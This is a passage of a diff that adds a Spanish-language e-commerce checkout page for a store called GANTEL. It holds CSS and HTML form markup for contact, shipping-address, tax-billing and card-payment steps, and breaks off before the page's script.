@@ -1,0 +1,1378 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Pago — GANTEL</title>
+<style>
+  :root{
+    --bg:#0a0a0a;
+    --bg-elev:#141414;
+    --text:#ffffff;
+    --text-secondary:#b9b9b4;
+    --border:#2a2a26;
+    --border-soft:#221f1c;
+    --yellow:#ffe000;
+    --yellow-dark:#e0c400;
+    --green:#25D366;
+    --accent-red:#d93b3b;
+  }
+  *{box-sizing:border-box;margin:0;padding:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;-webkit-font-smoothing:antialiased;-webkit-tap-highlight-color:transparent;}
+  html,body{background:var(--bg);color:var(--text);overflow-x:hidden;}
+  a{color:inherit;}
+  button{font-family:inherit;}
+  img{max-width:100%;display:block;}
+  input,select,textarea{font-family:inherit;}
+
+  /* ---------- HEADER ---------- */
+  .topbar-pago{
+    display:flex;align-items:center;justify-content:center;position:relative;
+    padding:16px 16px;border-bottom:1px solid var(--border-soft);
+    position:sticky;top:0;background:var(--bg);z-index:50;
+  }
+  .brand-logo-pago{display:flex;align-items:center;justify-content:center;}
+  .brand-logo-pago img{height:30px;width:auto;object-fit:contain;}
+  .back-link-pago{
+    position:absolute;left:14px;top:50%;transform:translateY(-50%);
+    font-size:11px;color:var(--text-secondary);text-decoration:none;letter-spacing:.3px;
+    padding:8px;margin:-8px;
+  }
+
+  .checkout-shell{max-width:600px;margin:0 auto;padding:0 16px 56px;}
+
+  @media (max-width:380px){
+    .checkout-shell{padding-left:14px;padding-right:14px;}
+  }
+
+  /* ---------- DIVIDERS ---------- */
+  .divider{height:1px;background:var(--border-soft);width:100%;}
+  .divider.thick{margin:2px 0;}
+
+  /* ---------- RESUMEN DE COMPRA ---------- */
+  .summary-toggle{
+    display:flex;align-items:center;justify-content:space-between;gap:12px;
+    padding:17px 0;cursor:pointer;background:none;border:none;width:100%;color:var(--text);
+  }
+  .summary-toggle-left{display:flex;align-items:center;gap:8px;}
+  .summary-toggle-left svg{width:14px;height:14px;transition:transform .25s ease;flex-shrink:0;}
+  .summary-toggle-left svg.open{transform:rotate(180deg);}
+  .summary-toggle-text{font-size:14px;text-decoration:underline;text-underline-offset:3px;}
+  .summary-toggle-total{font-size:21px;font-weight:800;white-space:nowrap;}
+
+  .summary-dropdown{display:none;padding-bottom:16px;}
+  .summary-dropdown.open{display:block;}
+  .summary-items-list{display:flex;flex-direction:column;gap:12px;padding-bottom:14px;}
+  .summary-product-item{display:flex;align-items:center;gap:12px;}
+  .summary-item-img-wrapper{position:relative;width:48px;height:48px;background:#1a1a1a;border:1px solid var(--border);border-radius:8px;flex-shrink:0;overflow:hidden;}
+  .summary-item-img{width:100%;height:100%;object-fit:cover;}
+  .summary-item-badge{position:absolute;top:-6px;right:-6px;background:#fff;color:#000;font-size:9.5px;font-weight:800;width:18px;height:18px;border-radius:50%;display:flex;align-items:center;justify-content:center;}
+  .summary-item-info{flex-grow:1;min-width:0;}
+  .summary-item-name{font-size:12.5px;font-weight:600;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;}
+  .summary-item-price{font-size:12.5px;font-weight:700;text-align:right;flex-shrink:0;}
+  .cost-breakdown{display:flex;flex-direction:column;gap:8px;}
+  .cost-row{display:flex;justify-content:space-between;font-size:13px;color:var(--text-secondary);}
+  .cost-row.total-row{font-size:14px;font-weight:700;color:var(--text);}
+
+  /* ---------- STEPPER ---------- */
+  .stepper{display:flex;align-items:flex-start;justify-content:center;padding:22px 0 24px;}
+  .step-node{display:flex;flex-direction:column;align-items:center;gap:8px;width:82px;}
+  .step-circle{
+    width:32px;height:32px;border-radius:50%;border:1.5px solid #55554f;
+    display:flex;align-items:center;justify-content:center;flex-shrink:0;
+  }
+  .step-circle svg{width:14px;height:14px;}
+  .step-node.done .step-circle,.step-node.current .step-circle{border-color:#d5d5cf;}
+  .step-label{font-size:12px;color:#6f6f68;letter-spacing:.15px;}
+  .step-node.done .step-label{color:var(--text-secondary);}
+  .step-node.current .step-label{color:#fff;font-weight:700;}
+  .step-line{flex:1;height:1px;background:#3a3a36;margin-top:16px;max-width:56px;}
+
+  /* ---------- CUPÓN ---------- */
+  .coupon-box{
+    width:100%;border:1px solid var(--border);border-radius:8px;padding:14px;
+    background:var(--bg-elev);color:var(--text);text-align:center;font-size:13.5px;
+    text-decoration:underline;text-underline-offset:3px;cursor:pointer;margin-bottom:8px;
+    transition:border-color .18s ease;
+  }
+  .coupon-box:hover{border-color:#54534c;}
+  .coupon-form{display:none;gap:10px;padding:12px 2px 8px;animation:fadeIn .2s ease;}
+  .coupon-form.open{display:flex;}
+  .coupon-form input{
+    flex-grow:1;background:var(--bg-elev);border:1px solid var(--border);border-radius:8px;
+    color:var(--text);padding:12px 13px;font-size:15px;outline:none;
+  }
+  .coupon-form button{
+    background:var(--yellow);color:#000;border:none;border-radius:8px;padding:0 18px;
+    font-size:12px;font-weight:800;text-transform:uppercase;cursor:pointer;flex-shrink:0;
+  }
+  .coupon-msg{font-size:12px;color:var(--text-secondary);padding:0 2px 12px;display:none;}
+  .coupon-msg.show{display:block;animation:fadeIn .2s ease;}
+
+  /* ---------- ACCESO RÁPIDO ---------- */
+  .quick-access-row{display:flex;align-items:center;justify-content:space-between;padding:16px 0;}
+  .quick-access-left{display:flex;align-items:center;gap:9px;font-size:13.5px;font-weight:600;}
+  .quick-access-left svg{width:15px;height:15px;}
+  .nube-badge{display:flex;align-items:center;gap:7px;}
+  .nube-badge img{height:19px;width:auto;object-fit:contain;filter:brightness(0) invert(1);opacity:.92;}
+
+  /* ---------- FILAS DE INFO ---------- */
+  .info-row{display:flex;align-items:flex-start;gap:13px;padding:15px 0;animation:fadeIn .25s ease;}
+  .info-icon{width:19px;height:19px;flex-shrink:0;margin-top:2px;color:#fff;}
+  .info-icon svg{width:19px;height:19px;}
+  .info-body{flex-grow:1;min-width:0;}
+  .info-primary{font-size:14px;line-height:1.45;color:#fff;}
+  .info-primary b{font-weight:700;}
+  .info-sub{font-size:12.5px;color:var(--text-secondary);margin-top:4px;line-height:1.45;}
+  .info-action{
+    font-size:13px;text-decoration:underline;text-underline-offset:2px;color:#fff;
+    white-space:nowrap;flex-shrink:0;cursor:pointer;background:none;border:none;font-family:inherit;
+    padding:6px 0 6px 8px;
+  }
+  .cxo-section{display:none;}
+  .cxo-section.visible{display:block;}
+  .cxo-section .info-row{display:none;}
+  .cxo-section.filled .info-row{display:flex;}
+  .cxo-section .inline-form{display:block;}
+  .cxo-section.filled .inline-form{display:none;}
+
+  /* ---------- FORMULARIOS EN LÍNEA ---------- */
+  .inline-form{padding:6px 0 22px 32px;animation:fadeIn .25s ease;}
+  .form-grid{display:grid;grid-template-columns:1fr;gap:12px;}
+  .form-grid.two-col{grid-template-columns:1fr 1fr;}
+  .form-group{display:flex;flex-direction:column;gap:6px;}
+  .form-group.full{grid-column:1/-1;}
+  label{font-size:10px;font-weight:700;text-transform:uppercase;color:var(--text-secondary);letter-spacing:.5px;}
+  input,select{
+    width:100%;padding:12px 13px;font-size:15px;border:1px solid var(--border);
+    background:var(--bg-elev);color:var(--text);outline:none;border-radius:8px;-webkit-appearance:none;
+    transition:border-color .18s ease,box-shadow .18s ease;
+  }
+  input:focus,select:focus{border-color:var(--yellow);box-shadow:0 0 0 2px rgba(255,224,0,.12);}
+  input::placeholder{color:#6f6f68;font-size:13.5px;}
+  .select-wrapper{position:relative;}
+  select{cursor:pointer;padding-right:34px;}
+  .select-wrapper::after{
+    content:'';position:absolute;right:14px;top:50%;transform:translateY(-50%);
+    width:0;height:0;border-left:4px solid transparent;border-right:4px solid transparent;
+    border-top:5px solid #b9b9b4;pointer-events:none;
+  }
+  .btn-continue{
+    background:var(--yellow);color:#000;border:none;border-radius:9px;padding:14px 20px;
+    font-size:12px;font-weight:800;text-transform:uppercase;letter-spacing:.4px;cursor:pointer;
+    margin-top:14px;width:100%;
+  }
+
+  .checkbox-premium-wrapper{display:flex;align-items:center;gap:11px;padding:13px 2px;cursor:pointer;user-select:none;position:relative;}
+  .checkbox-premium-wrapper input[type="checkbox"]{position:absolute;opacity:0;height:0;width:0;pointer-events:none;}
+  .custom-checkmark{width:19px;height:19px;border:1.5px solid var(--border);background:var(--bg-elev);border-radius:5px;display:inline-block;position:relative;flex-shrink:0;}
+  .checkbox-premium-wrapper input:checked ~ .custom-checkmark{background:var(--yellow);border-color:var(--yellow);}
+  .checkbox-premium-wrapper input:checked ~ .custom-checkmark::after{content:'';position:absolute;left:6px;top:2.5px;width:4.5px;height:9px;border:solid #000;border-width:0 2.3px 2.3px 0;transform:rotate(45deg);}
+  .checkbox-label-text{font-size:13px;font-weight:500;color:#fff;}
+  .factura-a-panel{display:none;background:var(--bg-elev);border:1px solid var(--border);border-radius:10px;padding:14px;margin-top:8px;}
+
+  .notas-textarea-wrap{display:none;padding:4px 0 20px 32px;}
+  .notas-textarea-wrap.open{display:block;animation:fadeIn .25s ease;}
+  textarea{
+    width:100%;min-height:76px;padding:12px 13px;font-size:15px;border:1px solid var(--border);
+    background:var(--bg-elev);color:var(--text);outline:none;border-radius:8px;resize:vertical;
+  }
+
+  @keyframes fadeIn{from{opacity:0;transform:translateY(-4px);}to{opacity:1;transform:translateY(0);}}
+
+  @media (max-width:380px){
+    .form-grid.two-col{grid-template-columns:1fr;}
+    .inline-form{padding-left:0;}
+    .notas-textarea-wrap{padding-left:0;}
+  }
+
+  /* ---------- MEDIO DE PAGO ---------- */
+  .pago-section{display:none;}
+  .pago-section.visible{display:block;animation:fadeIn .3s ease;}
+  .section-title{font-size:18px;font-weight:800;padding:22px 0 14px;}
+  .payment-options{display:flex;flex-direction:column;gap:10px;padding-bottom:6px;}
+  .payment-card{
+    display:flex;align-items:center;justify-content:space-between;gap:12px;
+    background:var(--bg-elev);border:1px solid var(--border);border-radius:10px;
+    padding:15px 16px;cursor:pointer;transition:border-color .18s ease;
+  }
+  .payment-card:hover{border-color:#54534c;}
+  .payment-card.selected{border-color:#74746e;}
+  .payment-card-left{display:flex;align-items:center;gap:13px;}
+  .radio-dot{
+    width:18px;height:18px;border-radius:50%;border:1.5px solid #6f6f68;
+    display:flex;align-items:center;justify-content:center;flex-shrink:0;
+  }
+  .payment-card.selected .radio-dot{border-color:var(--accent-red);}
+  .payment-card.selected .radio-dot::after{
+    content:'';width:8px;height:8px;border-radius:50%;background:var(--accent-red);
+  }
+  .payment-card-left svg{width:20px;height:20px;flex-shrink:0;color:#fff;}
+  .payment-card-title{font-size:14.5px;font-weight:600;color:#fff;}
+  .pagas-badge{display:inline-block;margin-top:6px;background:var(--yellow);color:#000;font-size:12px;font-weight:800;padding:3px 8px;border-radius:4px;}
+  .payment-card-right svg{width:18px;height:18px;color:#8a8a84;flex-shrink:0;}
+
+  /* ---------- PROCESANDO + 3 CIRCULITOS TITILANDO ---------- */
+  .processing-box{
+    display:none;background:#1c1c1a;border:1px solid #3c3c38;border-radius:8px;
+    padding:14px 16px;margin-top:24px;align-items:flex-start;gap:11px;
+    animation:fadeIn .2s ease;
+  }
+  .processing-box.show{display:flex;}
+  .processing-box-icon{
+    width:18px;height:18px;border-radius:50%;border:1.5px solid #d4d4ce;color:#fff;
+    font-size:11px;font-weight:700;display:flex;align-items:center;justify-content:center;
+    flex-shrink:0;margin-top:2px;
+  }
+  .processing-box-text{font-size:13.5px;line-height:1.45;color:#e5e5e0;}
+
+  /* ---------- BOTÓN FINAL ---------- */
+  .btn-final{
+    width:100%;background:var(--yellow);color:#000;border:none;border-radius:10px;
+    padding:17px;font-size:15.5px;font-weight:800;cursor:pointer;margin:18px 0 10px;
+    min-height:54px;display:flex;align-items:center;justify-content:center;
+    transition:filter .15s ease,transform .1s ease;
+  }
+  .btn-final:hover:not(:disabled){filter:brightness(1.05);}
+  .btn-final:active:not(:disabled){transform:scale(.99);}
+  .btn-final:disabled{background:#525866;color:#fff;cursor:not-allowed;}
+  .btn-final.processing{background:#4f5868;color:#fff;}
+
+  .dots-loader{display:inline-flex;align-items:center;gap:6px;}
+  .dots-loader span{
+    width:8px;height:8px;border-radius:50%;background:#fff;
+    animation:dotBlink 1.1s infinite ease-in-out;
+  }
+  .dots-loader span:nth-child(2){animation-delay:.18s;}
+  .dots-loader span:nth-child(3){animation-delay:.36s;}
+  @keyframes dotBlink{
+    0%,80%,100%{opacity:.25;transform:scale(.8);}
+    40%{opacity:1;transform:scale(1.15);}
+  }
+
+  /* ---------- DETALLE TARJETA ---------- */
+  .card-detail-view{display:none;animation:fadeIn .25s ease;}
+  .card-detail-view.visible{display:block;}
+  .payment-card.static{cursor:default;border-bottom:2.5px solid var(--accent-red);border-radius:10px 10px 0 0;}
+  .card-form{padding:16px 0 4px;display:flex;flex-direction:column;gap:12px;}
+  .card-form .form-grid.two-col{grid-template-columns:1fr 1fr;}
+  .cvv-wrap{position:relative;}
+  .cvv-wrap input{padding-right:38px;}
+
+  .card-number-wrap{position:relative;}
+  .card-number-wrap input{padding-right:52px;}
+  .card-type-logo{
+    position:absolute;right:10px;top:50%;transform:translateY(-50%) scale(.92);
+    width:34px;height:22px;background:#fff;border-radius:4px;display:none;
+    align-items:center;justify-content:center;padding:3px 5px;
+    opacity:0;transition:opacity .18s ease,transform .18s ease;pointer-events:none;
+  }
+  .card-type-logo.show{display:flex;opacity:1;transform:translateY(-50%) scale(1);}
+  .card-type-logo img{max-width:100%;max-height:100%;object-fit:contain;}
+  .cvv-info-btn{
+    position:absolute;right:12px;top:50%;transform:translateY(-50%);
+    width:20px;height:20px;border-radius:50%;border:1.5px solid #6f6f68;background:none;
+    color:#8a8a83;font-size:12px;font-weight:700;cursor:pointer;display:flex;align-items:center;justify-content:center;
+    padding:0;
+  }
+  .cvv-hint{
+    display:none;position:absolute;top:calc(100% + 10px);right:0;z-index:201;width:236px;
+    background:var(--bg-elev);border:1px solid var(--border);border-radius:12px;padding:12px 14px;
+    box-shadow:0 10px 30px rgba(0,0,0,.45);
+  }
+  .cvv-hint.show{display:block;animation:fadeIn .18s ease;}
+  .cvv-hint-card{display:flex;align-items:center;gap:10px;background:#1c1c18;border:1px solid var(--border-soft);border-radius:8px;padding:7px 9px;margin-bottom:8px;}
+  .cvv-hint-card-strip{flex-grow:1;height:14px;background:#2a2a26;border-radius:3px;}
+  .cvv-hint-card-code{background:#fff;color:#000;font-size:10px;font-weight:800;padding:2px 6px;border-radius:3px;}
+  .cvv-hint-text{font-size:11.5px;line-height:1.45;color:var(--text-secondary);}
+  .cvv-hint-text b{color:#fff;}
+
+  .save-card-row{display:flex;align-items:center;gap:11px;padding:10px 2px;cursor:pointer;user-select:none;position:relative;}
+  .save-card-row input[type="checkbox"]{position:absolute;opacity:0;height:0;width:0;pointer-events:none;}
+  .save-card-row .custom-checkmark{width:19px;height:19px;border:1.5px solid var(--border);background:var(--bg-elev);border-radius:5px;display:inline-block;position:relative;flex-shrink:0;}
+  .save-card-row input:checked ~ .custom-checkmark{background:var(--yellow);border-color:var(--yellow);}
+  .save-card-row input:checked ~ .custom-checkmark::after{content:'';position:absolute;left:6px;top:2.5px;width:4.5px;height:9px;border:solid #000;border-width:0 2.3px 2.3px 0;transform:rotate(45deg);}
+  .save-card-row .checkbox-label-text{font-size:13px;font-weight:500;color:#fff;}
+
+  .saved-cards-block{display:none;padding:12px 0 6px;}
+  .saved-cards-block.show{display:block;}
+  .saved-cards-title{font-size:12.5px;color:var(--text-secondary);margin-bottom:8px;}
+  .saved-card-chip{display:flex;align-items:center;gap:10px;background:var(--bg-elev);border:1.5px solid var(--border);border-radius:10px;padding:11px 12px;cursor:pointer;margin-bottom:8px;}
+  .saved-card-chip.selected{border-color:var(--yellow);}
+  .saved-card-chip-logo{width:34px;height:22px;background:#fff;border-radius:4px;display:flex;align-items:center;justify-content:center;flex-shrink:0;padding:2px 4px;}
+  .saved-card-chip-logo img{max-width:100%;max-height:100%;object-fit:contain;}
+  .saved-card-chip-info{flex-grow:1;min-width:0;}
+  .saved-card-chip-numero{font-size:13px;font-weight:700;}
+  .saved-card-chip-venc{font-size:11px;color:var(--text-secondary);margin-top:2px;}
+  .saved-card-chip-radio{width:16px;height:16px;border-radius:50%;border:1.5px solid #55554f;flex-shrink:0;position:relative;}
+  .saved-card-chip.selected .saved-card-chip-radio{border-color:var(--yellow);}
+  .saved-card-chip.selected .saved-card-chip-radio::after{content:'';position:absolute;inset:3px;border-radius:50%;background:var(--yellow);}
+  .saved-card-chip-borrar{background:none;border:none;color:#6f6f68;font-size:14px;cursor:pointer;padding:2px 6px;}
+  .usar-otra-tarjeta-link{background:none;border:none;color:var(--text-secondary);font-size:12.5px;text-decoration:underline;cursor:pointer;margin-bottom:10px;}
+  .en-uso-tarjeta-guardada .card-form-campo-nuevo{display:none;}
+  .en-uso-tarjeta-guardada .form-grid.two-col{grid-template-columns:1fr;}
+  .grupo-cuotas{display:none;}
+  .grupo-cuotas.show{display:block;animation:fadeIn .2s ease;}
+  .cvv-en-uso-info{display:flex;align-items:center;gap:10px;background:var(--bg-elev);border:1px solid var(--border);border-radius:10px;padding:11px 12px;}
+  .cvv-en-uso-logo{width:34px;height:22px;background:#fff;border-radius:4px;display:flex;align-items:center;justify-content:center;padding:2px 4px;}
+  .cvv-en-uso-logo img{max-width:100%;max-height:100%;object-fit:contain;}
+  .cvv-en-uso-texto{font-size:12.5px;font-weight:600;}
+
+  .accepted-cards{padding:16px 0 4px;}
+  .accepted-cards-title{font-size:13px;color:var(--text-secondary);margin-bottom:10px;}
+  .card-logos-row{display:flex;flex-wrap:wrap;align-items:center;gap:8px;}
+  .card-logo-box{width:54px;height:35px;background:#fff;border-radius:5px;display:flex;align-items:center;justify-content:center;padding:5px 7px;flex-shrink:0;}
+  .card-logo-box img{max-width:100%;max-height:100%;object-fit:contain;}
+  .ver-mas-link{display:inline-block;margin-top:10px;font-size:13px;text-decoration:underline;color:#fff;background:none;border:none;cursor:pointer;padding:4px 0;}
+
+  .compra-segura-bar{
+    display:flex;align-items:center;justify-content:space-between;gap:12px;
+    background:var(--bg-elev);border-top:1px solid var(--border-soft);border-bottom:1px solid var(--border-soft);
+    padding:13px 16px;margin:16px -16px 0;
+  }
+  .cs-left{display:flex;align-items:center;gap:8px;font-size:13px;font-weight:600;color:var(--text-secondary);}
+  .cs-left svg{width:15px;height:15px;}
+  .cs-nube{display:flex;align-items:center;gap:6px;}
+  .cs-nube img{height:16px;width:auto;filter:brightness(0) invert(1);opacity:.9;}
+  .cs-nube svg{width:14px;height:14px;color:var(--text-secondary);}
+
+  .cambiar-opcion-btn{
+    display:block;width:100%;text-align:center;background:none;border:none;color:#fff;
+    font-size:13.5px;text-decoration:underline;cursor:pointer;padding:16px 0 4px;
+  }
+</style>
+</head>
+<body>
+
+<header class="topbar-pago">
+  <a href="index.html" class="back-link-pago">&larr; Tienda</a>
+  <a href="index.html" class="brand-logo-pago"><img src="logo1.png" alt="GANTEL"></a>
+</header>
+
+<main class="checkout-shell">
+  <div id="checkoutMainContent">
+    <button type="button" class="summary-toggle" id="btnToggleSummary">
+      <span class="summary-toggle-left">
+        <svg id="chevronSummary" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><polyline points="6 9 12 15 18 9"></polyline></svg>
+        <span class="summary-toggle-text">Ver detalles de mi compra</span>
+      </span>
+      <span class="summary-toggle-total" id="summaryToggleTotal">$0,00</span>
+    </button>
+
+    <div class="summary-dropdown" id="summaryDropdown">
+      <div class="summary-items-list" id="summaryProductsList"></div>
+      <div class="cost-breakdown">
+        <div class="cost-row"><span>Subtotal</span><span id="summarySubtotal">$0,00</span></div>
+        <div class="cost-row"><span>Envío</span><span id="summaryEnvio" style="color:var(--green);font-weight:600;">Gratis</span></div>
+        <div class="cost-row total-row"><span>Total</span><span id="summaryTotal">$0,00</span></div>
+      </div>
+    </div>
+
+    <div class="divider"></div>
+
+    <div class="stepper">
+      <div class="step-node done">
+        <div class="step-circle"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg></div>
+        <span class="step-label">Carrito</span>
+      </div>
+      <div class="step-line"></div>
+      <div class="step-node" id="nodeEntrega">
+        <div class="step-circle" id="circleEntrega"><span style="font-size:12px;color:#6f6f68;">2</span></div>
+        <span class="step-label">Entrega</span>
+      </div>
+      <div class="step-line"></div>
+      <div class="step-node current" id="nodePago">
+        <div class="step-circle"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="2" y="5" width="20" height="14" rx="2"></rect><line x1="2" y1="10" x2="22" y2="10"></line></svg></div>
+        <span class="step-label">Pago</span>
+      </div>
+    </div>
+
+    <button type="button" class="coupon-box" id="couponToggle">Agregar cupón de descuento</button>
+    <div class="coupon-form" id="couponForm">
+      <input type="text" id="couponInput" placeholder="Código de cupón">
+      <button type="button" id="btnAplicarCupon">Aplicar</button>
+    </div>
+    <div class="coupon-msg" id="couponMsg"></div>
+
+    <div class="divider thick"></div>
+
+    <div class="quick-access-row">
+      <div class="quick-access-left">
+        <svg viewBox="0 0 24 24" fill="currentColor"><path d="M13 2 3 14h7l-1 8 10-12h-7l1-8z"></path></svg>
+        <span>Acceso rápido</span>
+      </div>
+      <div class="nube-badge">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/7/78/Logo_de_Tiendanube.svg" alt="Tiendanube">
+      </div>
+    </div>
+
+    <div class="divider"></div>
+
+    <!-- ===================== CUENTA ===================== -->
+    <div class="cxo-section visible" id="secCuenta">
+      <div class="info-row">
+        <div class="info-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path><circle cx="12" cy="7" r="4"></circle></svg></div>
+        <div class="info-body"><div class="info-primary" id="cuentaTexto"></div></div>
+        <button type="button" class="info-action" onclick="abrirEdicion('cuenta')">Salir</button>
+      </div>
+      <div class="inline-form">
+        <div class="form-grid">
+          <div class="form-group full">
+            <label for="email">Correo electrónico *</label>
+            <input type="email" id="email" required placeholder="ejemplo@correo.com" oninput="sincronizarEntradaAStorage(this)">
+          </div>
+          <div class="form-group full">
+            <label for="telefono">Teléfono celular *</label>
+            <input type="tel" id="telefono" required placeholder="1123456789 (10 dígitos sin 0 ni 15)" inputmode="numeric" pattern="[0-9]{10}" maxlength="10" oninput="this.value=this.value.replace(/[^0-9]/g,'');sincronizarEntradaAStorage(this);">
+          </div>
+        </div>
+        <button type="button" class="btn-continue" onclick="guardarCuenta()">Continuar al envío</button>
+      </div>
+    </div>
+
+    <div class="divider"></div>
+
+    <!-- ===================== DIRECCIÓN ===================== -->
+    <div class="cxo-section" id="secDireccion">
+      <div class="info-row">
+        <div class="info-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 10c0 7-9 12-9 12s-9-5-9-12a9 9 0 0 1 18 0z"></path><circle cx="12" cy="10" r="3"></circle></svg></div>
+        <div class="info-body"><div class="info-primary" id="direccionTexto"></div></div>
+        <button type="button" class="info-action" onclick="abrirEdicion('direccion')">Cambiar</button>
+      </div>
+      <div class="inline-form">
+        <div class="form-grid two-col">
+          <div class="form-group">
+            <label for="nombre">Nombre *</label>
+            <input type="text" id="nombre" oninput="sincronizarEntradaAStorage(this)">
+          </div>
+          <div class="form-group">
+            <label for="apellido">Apellido *</label>
+            <input type="text" id="apellido" oninput="sincronizarEntradaAStorage(this)">
+          </div>
+          <div class="form-group full">
+            <label for="direccion">Calle y número *</label>
+            <input type="text" id="direccion" placeholder="Av. de Mayo 123" oninput="sincronizarEntradaAStorage(this)">
+          </div>
+          <div class="form-group">
+            <label for="depto">Depto / Piso (opcional)</label>
+            <input type="text" id="depto" placeholder="Piso 2 B" oninput="sincronizarEntradaAStorage(this)">
+          </div>
+          <div class="form-group">
+            <label for="barrio">Barrio (opcional)</label>
+            <input type="text" id="barrio" placeholder="Centro" oninput="sincronizarEntradaAStorage(this)">
+          </div>
+          <div class="form-group">
+            <label for="ciudad">Ciudad *</label>
+            <input type="text" id="ciudad" placeholder="Localidad" oninput="sincronizarEntradaAStorage(this)">
+          </div>
+          <div class="form-group">
+            <label for="provincia">Provincia *</label>
+            <div class="select-wrapper">
+              <select id="provincia" onchange="sincronizarEntradaAStorage(this)">
+                <option value="CABA">CABA</option>
+                <option value="Buenos Aires">Buenos Aires</option>
+                <option value="Catamarca">Catamarca</option>
+                <option value="Chaco">Chaco</option>
+                <option value="Chubut">Chubut</option>
+                <option value="Córdoba">Córdoba</option>
+                <option value="Corrientes">Corrientes</option>
+                <option value="Entre Ríos">Entre Ríos</option>
+                <option value="Formosa">Formosa</option>
+                <option value="Jujuy">Jujuy</option>
+                <option value="La Pampa">La Pampa</option>
+                <option value="La Rioja">La Rioja</option>
+                <option value="Mendoza">Mendoza</option>
+                <option value="Misiones">Misiones</option>
+                <option value="Neuquén">Neuquén</option>
+                <option value="Río Negro">Río Negro</option>
+                <option value="Salta">Salta</option>
+                <option value="San Juan">San Juan</option>
+                <option value="San Luis">San Luis</option>
+                <option value="Santa Cruz">Santa Cruz</option>
+                <option value="Santa Fe">Santa Fe</option>
+                <option value="Santiago del Estero">Santiago del Estero</option>
+                <option value="Tierra del Fuego">Tierra del Fuego, Antártida e Islas del Atlántico Sur</option>
+                <option value="Tucumán">Tucumán</option>
+              </select>
+            </div>
+          </div>
+          <div class="form-group full">
+            <label for="codigo_postal">Código postal *</label>
+            <input type="text" id="codigo_postal" placeholder="Cod. zona" oninput="sincronizarEntradaAStorage(this)">
+          </div>
+        </div>
+        <button type="button" class="btn-continue" onclick="guardarDireccion()">Continuar a facturación</button>
+      </div>
+    </div>
+
+    <div class="divider"></div>
+
+    <!-- ===================== FACTURACIÓN ===================== -->
+    <div class="cxo-section" id="secFacturacion">
+      <div class="info-row">
+        <div class="info-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M9 2h6l3 3v17H6V5l3-3z"></path><line x1="9" y1="9" x2="15" y2="9"></line><line x1="9" y1="13" x2="15" y2="13"></line><line x1="9" y1="17" x2="12" y2="17"></line></svg></div>
+        <div class="info-body"><div class="info-primary" id="facturacionTexto"></div></div>
+        <button type="button" class="info-action" onclick="abrirEdicion('facturacion')">Cambiar</button>
+      </div>
+      <div class="inline-form">
+        <div class="form-grid">
+          <div class="form-group full">
+            <label for="dni_cuit">DNI o CUIT del titular *</label>
+            <input type="text" id="dni_cuit" placeholder="Nº de documento o CUIT" inputmode="numeric" oninput="this.value=this.value.replace(/[^0-9]/g,'');sincronizarEntradaAStorage(this);">
+          </div>
+        </div>
+        <label class="checkbox-premium-wrapper" for="chkFacturaA">
+          <input type="checkbox" id="chkFacturaA" onchange="alternarFacturaAPanel();sincronizarEntradaAStorage(this);">
+          <span class="custom-checkmark"></span>
+          <span class="checkbox-label-text">Necesito Factura A</span>
+        </label>
+        <div class="factura-a-panel" id="facturaAPanel">
+          <div class="form-grid">
+            <div class="form-group full">
+              <label for="cuit_fiscal">CUIT fiscal *</label>
+              <input type="text" id="cuit_fiscal" placeholder="30-XXXXXXXX-X" oninput="sincronizarEntradaAStorage(this)">
+            </div>
+            <div class="form-group full">
+              <label for="razon_social">Razón social *</label>
+              <input type="text" id="razon_social" placeholder="Empresa S.A." oninput="sincronizarEntradaAStorage(this)">
+            </div>
+            <div class="form-group full">
+              <label for="condicion_iva">Condición IVA *</label>
+              <div class="select-wrapper">
+                <select id="condicion_iva" onchange="sincronizarEntradaAStorage(this)">
+                  <option value="Responsable Inscripto">Responsable Inscripto</option>
+                  <option value="Monotributista">Monotributista</option>
+                </select>
+              </div>
+            </div>
+            <div class="form-group full">
+              <label for="direccion_fiscal">Dirección fiscal *</label>
+              <input type="text" id="direccion_fiscal" placeholder="Dirección legal" oninput="sincronizarEntradaAStorage(this)">
+            </div>
+          </div>
+        </div>
+        <button type="button" class="btn-continue" onclick="guardarFacturacion()">Continuar al pago</button>
+      </div>
+    </div>
+
+    <div class="divider"></div>
+
+    <!-- ===================== ENVÍO ===================== -->
+    <div class="cxo-section" id="secEnvio">
+      <div class="info-row">
+        <div class="info-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="1" y="7" width="15" height="13" rx="1"></rect><path d="M16 10h4l3 3v4h-7"></path><circle cx="6" cy="20" r="2"></circle><circle cx="18.5" cy="20" r="2"></circle></svg></div>
+        <div class="info-body">
+          <div class="info-primary"><b>Correo Argentino Clásico &middot; Envío gratis</b></div>
+          <div class="info-sub" id="envioFecha"></div>
+        </div>
+        <button type="button" class="info-action" onclick="abrirEdicion('direccion')">Cambiar</button>
+      </div>
+    </div>
+
+    <div class="divider"></div>
+
+    <!-- ===================== NOTAS DE PEDIDO ===================== -->
+    <div class="info-row">
+      <div class="info-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"></path></svg></div>
+      <div class="info-body">
+        <div class="info-primary"><b>Notas de pedido</b></div>
+      </div>
+      <button type="button" class="info-action" id="btnNotas" onclick="alternarNotas()">Agregar</button>
+    </div>
+    <div class="notas-textarea-wrap" id="notasWrap">
